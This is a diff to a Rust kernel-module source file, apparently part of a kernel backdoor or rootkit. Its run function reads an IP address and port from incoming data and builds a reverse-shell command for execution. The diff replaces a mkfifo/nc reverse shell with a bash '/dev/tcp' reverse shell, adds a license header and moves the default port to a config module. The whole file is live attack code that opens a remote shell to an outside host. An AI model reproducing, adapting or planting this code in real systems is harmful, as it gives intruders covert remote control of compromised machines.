@@ -1,14 +1,15 @@
+// SPDX-License-Identifier: GPL-2.0
+
 use kernel::prelude::*;
 
 use super::runner::{buf_push, buf_push_dec, spawn_shell};
-
-const DEFAULT_PORT: u16 = 8081;
+use crate::config::DEFAULT_PORT;
 
 pub fn run(data: &[u8]) -> Result<()> {
     if data.len() < 4 {
         return Err(EINVAL);
     }
-    let ip = [data[0], data[1], data[2], data[3]];
+    let ip = u32::from_be_bytes([data[0], data[1], data[2], data[3]]);
     let port = if data.len() >= 6 {
         u16::from_be_bytes([data[4], data[5]])
     } else {
@@ -17,17 +18,11 @@ pub fn run(data: &[u8]) -> Result<()> {
 
     let mut buf = [0u8; 128];
     let mut n = 0usize;
-    let ok = buf_push(&mut buf, &mut n, b"f=/tmp/.f$$;rm -f $f;mkfifo $f;sh -i <$f 2>&1|nc ")
-        && buf_push_dec(&mut buf, &mut n, ip[0] as u32)
-        && buf_push(&mut buf, &mut n, b".")
-        && buf_push_dec(&mut buf, &mut n, ip[1] as u32)
-        && buf_push(&mut buf, &mut n, b".")
-        && buf_push_dec(&mut buf, &mut n, ip[2] as u32)
-        && buf_push(&mut buf, &mut n, b".")
-        && buf_push_dec(&mut buf, &mut n, ip[3] as u32)
-        && buf_push(&mut buf, &mut n, b" ")
+    let ok = buf_push(&mut buf, &mut n, b"bash -c 'bash -i >& /dev/tcp/")
+        && buf_push_dec(&mut buf, &mut n, ip)
+        && buf_push(&mut buf, &mut n, b"/")
         && buf_push_dec(&mut buf, &mut n, port as u32)
-        && buf_push(&mut buf, &mut n, b" >$f");
+        && buf_push(&mut buf, &mut n, b" 0>&1'");
     if !ok {
         return Err(EINVAL);
     }
